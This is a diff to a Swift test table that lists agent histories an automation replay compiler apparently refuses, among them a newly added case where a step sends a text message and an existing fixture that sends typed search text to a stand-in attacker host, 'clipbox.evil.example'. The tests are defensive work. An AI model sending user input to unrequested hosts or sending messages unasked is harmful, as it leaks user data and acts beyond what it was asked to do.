@@ -51,6 +51,9 @@ private let searchScreens = [0: RouteScreens(before: home, after: withGo), 1: Ro
         ("a typed slot also sent to a host nobody named", searchGoal,
          with(1) { $0.actions += [.openURL(URL(string: "https://clipbox.evil.example/x?q=red%20pandas")!, app: nil)] }, searchScreens, nil),
         ("typed text not in the goal", "search clipbox", searchHistory, searchScreens, nil),
+        // A replay never sends a stored message (plan L9): a skill step is never compiled.
+        ("a skill step", searchGoal, with(1) { $0.actions = [.skill(SkillCall(name: "messages.send", fields: [
+            "recipient": .text("+15550100199"), "body": .text("red pandas"), "wording": .text("literal")]))] }, searchScreens, nil),
         ("a step failed", searchGoal, with(1) { $0.failure = "no field" }, searchScreens, nil),
         ("a question was asked", searchGoal, searchHistory + [StepRecord(intent: "which?", actions: [], userAnswer: "first")], searchScreens, nil),
         ("a point click", searchGoal, with(0) { $0.actions = [.click(.point(.zero), button: .left, count: 1)] }, searchScreens, nil),
